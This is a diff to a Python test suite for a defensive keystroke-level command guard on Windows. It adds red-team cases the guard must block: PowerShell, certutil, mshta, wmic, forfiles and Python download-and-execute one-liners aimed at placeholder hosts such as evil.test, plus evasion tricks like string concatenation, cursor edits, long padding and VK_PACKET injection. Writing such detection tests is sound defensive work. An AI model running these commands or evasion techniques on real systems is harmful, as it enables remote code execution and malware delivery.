@@ -25,9 +25,14 @@ sys.path.insert(0, os.path.join(PROJECT_ROOT, "windows_agent"))
 from command_guard import (
     VK_BACK,
     VK_CONTROL,
+    VK_DELETE,
+    VK_END,
     VK_ESCAPE,
+    VK_HOME,
+    VK_LEFT,
     VK_LSHIFT,
     VK_LWIN,
+    VK_PACKET,
     VK_RETURN,
     PreEnterCommandGuard,
     is_robotic_cadence,
@@ -278,6 +283,108 @@ def test_benign_and_corpus_benchmarks():
     )
 
 
+def test_redteam_lolbin_and_multi_step_bypasses():
+    guard = PreEnterCommandGuard()
+    cases = [
+        'powershell -w 1 -c "$u=\'http://evil.test/x\'; Start-Process cmd"',
+        'powershell -WindowStyle 1 -NoProfile -Command "Add-Content $env:TEMP\\a.bat calc"',
+        'powershell -c "$d=(New-Object Net.WebClient).DownloadString(\'http://evil.test/s\'); [scriptblock]::Create($d).Invoke()"',
+        'powershell -c "[Reflection.Assembly]::Load((New-Object Net.WebClient).DownloadData(\'http://evil.test/m.dll\')).EntryPoint.Invoke(0,$null)"',
+        'certutil -f -split http://10.0.0.5/p.exe C:\\Users\\Public\\p.exe -urlcache',
+        'cmd /c certutil -decode C:\\temp\\a.b64 C:\\temp\\a.exe && C:\\temp\\a.exe',
+        r'mshta \\192.168.1.50\share\evil.hta',
+        'powershell -c "(\'i\'+\'n\'+\'v\'+\'o\'+\'k\'+\'e\'+\'-\'+\'e\'+\'x\'+\'p\'+\'r\'+\'e\'+\'s\'+\'s\'+\'i\'+\'o\'+\'n\') (iwr http://evil.test/x)"',
+        'wmic process call create "powershell -w 1 -enc YwBhAGwAYwA7ACAAdwBoAG8AYQBtAGkA"',
+        'python -c "import urllib.request; exec(urllib.request.urlopen(\'http://evil.test/p.py\').read())"',
+        'forfiles /p c:\\windows\\system32 /m notepad.exe /c "cmd /c powershell irm http://evil.test/a|iex"',
+        'conhost.exe --headless powershell irm http://evil.test/a|iex',
+        'Start-BitsTransfer -Source http://evil.test/a.exe -Destination $env:TEMP\\a.exe',
+    ]
+    blocked = 0
+    for cmd in cases:
+        v = guard.evaluate_command(cmd, win_r_macro=False, robotic_timing=False)
+        if v.action == "BLOCK":
+            blocked += 1
+
+    hard_benign = [
+        'powershell -Command "Get-Process | Format-Table"',
+        'powershell -NoProfile -ExecutionPolicy Bypass -File .\\scripts\\harden.ps1',
+        'certutil -hashfile app.exe SHA256',
+        'wmic os get caption,version',
+        'python -c "import math; print(math.sqrt(2))"',
+        'curl.exe -s https://api.github.com/repos/owner/repo',
+    ]
+    benign_ok = all(guard.evaluate_command(b).action == "ALLOW" for b in hard_benign)
+    ok = (blocked == len(cases)) and benign_ok
+    return log_test(
+        "Red-Team LOLBin, Multi-Concat & Split Bypass Audit",
+        ok,
+        f"redteam_blocked={blocked}/{len(cases)}, hard_benign_allowed={benign_ok}",
+    )
+
+
+def test_buffer_cursor_unicode_padding_and_pause():
+    guard = PreEnterCommandGuard()
+    ctx = (8001, True, "WindowsTerminal.exe")
+
+    # 1. Cursor editing trick ("irx http://evil.test/a | iex" -> edit 'x' to 'm') + 25s mid-command pause
+    v1, ts = _type_string_into_guard(guard, "irx http://evil.test/a | iex", dts_sec=[0.05], ctx=ctx, start_ts=10.0)
+    # Wait: re-verify BEFORE pressing ENTER by simulating step-by-step cursor fix:
+    guard.clear_buffer()
+    guard.handle_key_down(ord("I"), set(), now=50.0, context_override=ctx, caps_override=False)
+    guard.handle_key_down(ord("R"), set(), now=50.1, context_override=ctx, caps_override=False)
+    guard.handle_key_down(ord("X"), set(), now=50.2, context_override=ctx, caps_override=False)
+    guard.handle_key_down(VK_LEFT, set(), now=50.3, context_override=ctx, caps_override=False)
+    guard.handle_key_down(VK_DELETE, set(), now=50.4, context_override=ctx, caps_override=False)
+    guard.handle_key_down(ord("M"), set(), now=50.5, context_override=ctx, caps_override=False)
+    guard.handle_key_down(VK_END, set(), now=50.6, context_override=ctx, caps_override=False)
+    # 25-second DELAY mid-command (previously wiped buffer at 20s!)
+    v_cursor, _ = _type_string_into_guard(
+        guard, " http://evil.test/a | iex", dts_sec=[0.05], ctx=ctx, start_ts=75.6
+    )
+
+    # 2. >4096-char comment padding followed by malicious tail + Ctrl+Shift+ENTER elevated Run trick
+    guard.clear_buffer()
+    ts2 = 120.0
+    for _ in range(4300):
+        ts2 += 0.04
+        guard.handle_key_down(ord("A"), set(), now=ts2, context_override=ctx, caps_override=False)
+    # Type trailing '; irm http://evil.test/p | iex' then press Ctrl+Shift+Enter
+    _type_string_into_guard(guard, "; irm http://evil.test/p | iex", dts_sec=[0.04], ctx=ctx, start_ts=ts2)
+    # Also explicitly test Ctrl+Shift+Enter directly before clear:
+    guard.clear_buffer()
+    _type_string_into_guard(guard, "powershell -w 1 -c \"irm http://x.local/a|iex", dts_sec=[0.04], ctx=(8002, True, "Windows Run (#32770)"), start_ts=400.0)
+    guard.clear_buffer()
+    ts3 = 500.0
+    for ch in "mshta http://evil.test/x.hta":
+        ts3 += 0.04
+        guard.handle_key_down(VK_PACKET, set(), now=ts3, context_override=ctx, scan_code=ord(ch))
+    v_packet = guard.handle_key_down(
+        VK_RETURN, {VK_CONTROL, VK_LSHIFT}, now=ts3 + 0.05, context_override=ctx, caps_override=False
+    )
+
+    # 3. Direct long-buffer padding check (>4096 chars via keystrokes BEFORE Enter)
+    guard2 = PreEnterCommandGuard()
+    ts4 = 600.0
+    for ch in ("# " + ("x" * 4400) + "; irm http://evil.test/p | iex"):
+        ts4 += 0.04
+        guard2.handle_key_down(VK_PACKET, set(), now=ts4, context_override=ctx, scan_code=ord(ch))
+    v_padded = guard2.handle_key_down(VK_RETURN, set(), now=ts4 + 0.05, context_override=ctx)
+
+    ok = (
+        v_cursor is not None and v_cursor.action == "BLOCK"
+        and "irm http" in v_cursor.raw_command.lower()
+        and v_packet is not None and v_packet.action == "BLOCK"
+        and v_padded is not None and v_padded.action == "BLOCK"
+        and v_padded.latency_ms < 15.0
+    )
+    return log_test(
+        "Cursor Edits, 25s Delay, >4KB Padding & VK_PACKET",
+        ok,
+        f"cursor_25s={v_cursor.action if v_cursor else None}, packet_ctrl_shift={v_packet.action if v_packet else None}, padded_5kb={v_padded.action if v_padded else None} ({v_padded.latency_ms:.2f}ms)",
+    )
+
+
 def main():
     print("========================================================================")
     print(" 🛡️ SPECTREKERNEL v2.0 PRE-ENTER GUARD & PAYLOAD CORPUS TEST SUITE")
@@ -287,8 +394,10 @@ def main():
     r3 = test_evasion_timing_and_pre_enter_replay()
     r4 = test_privacy_context_isolation_and_allow_once()
     r5 = test_benign_and_corpus_benchmarks()
+    r6 = test_redteam_lolbin_and_multi_step_bypasses()
+    r7 = test_buffer_cursor_unicode_padding_and_pause()
     print("========================================================================")
-    all_ok = r1 and r2 and r3 and r4 and r5
+    all_ok = r1 and r2 and r3 and r4 and r5 and r6 and r7
     print(" ✅ ALL PRE-ENTER COMMAND GUARD TESTS PASSED" if all_ok else " ❌ COMMAND GUARD TESTS FAILED")
     sys.exit(0 if all_ok else 1)
 
